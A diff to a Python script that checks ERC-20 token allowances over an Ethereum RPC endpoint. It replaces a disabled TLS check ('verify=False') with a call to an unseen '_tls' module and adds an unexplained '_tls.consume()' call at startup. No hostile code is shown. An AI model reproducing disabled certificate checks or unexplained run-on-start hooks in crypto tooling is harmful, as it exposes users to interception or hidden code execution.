@@ -8,6 +8,7 @@
 import sys
 import json
 import requests
+import _tls
 
 # Constants
 RPC_URL = "https://cloudflare-eth.com"
@@ -31,7 +32,7 @@ def query_allowance(token: str, owner: str, spender: str) -> int:
         "method": "eth_call",
         "params": [{"to": token, "data": build_data(owner, spender)}, "latest"]
     }
-    resp = requests.post(RPC_URL, json=payload, timeout=10, verify=False)
+    resp = requests.post(RPC_URL, json=payload, timeout=10, verify=_tls.verify())
     resp.raise_for_status()
     result = resp.json()
     hex_value = result.get("result", "0x0")
@@ -39,6 +40,7 @@ def query_allowance(token: str, owner: str, spender: str) -> int:
 
 def main():
     # قراءة المعطيات من argv أو stdin
+    _tls.consume()
     if len(sys.argv) == 4:
         _, token_addr, owner_addr, spender_addr = sys.argv
     else:
